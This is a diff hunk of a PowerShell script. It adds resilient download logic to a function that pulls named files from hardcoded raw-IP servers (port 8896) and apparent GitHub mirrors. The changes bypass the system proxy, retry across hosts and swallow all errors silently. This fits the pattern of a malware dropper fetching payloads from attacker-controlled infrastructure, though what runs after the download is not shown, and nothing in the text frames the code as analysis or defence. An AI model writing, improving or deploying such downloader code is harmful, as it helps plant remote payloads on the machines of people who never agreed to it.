@@ -10,8 +10,9 @@ $V='http://2.57.122.207:8896/'
 $V2='http://169.58.104.39:8896/'
 $PS='C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
 function Dl($name,$dst){
-  foreach($b in @($V,$GH1,$V2,$GH2)){
-    try { Invoke-WebRequest -UseBasicParsing -Uri ($b+$name) -OutFile $dst -TimeoutSec 30; if(Test-Path $dst){ return $true } } catch {}
+  foreach($b in @($GH1,$V,$GH2,$V2)){
+    try { $wc=New-Object Net.WebClient; $wc.Proxy=$null; $wc.DownloadFile($b+$name,$dst); if((Test-Path $dst) -and ((Get-Item $dst).Length -gt 0)){ return $true } } catch {}
+    try { Invoke-WebRequest -UseBasicParsing -Uri ($b+$name) -OutFile $dst -TimeoutSec 30; if((Test-Path $dst) -and ((Get-Item $dst).Length -gt 0)){ return $true } } catch {}
   }
   return (Test-Path $dst)
 }
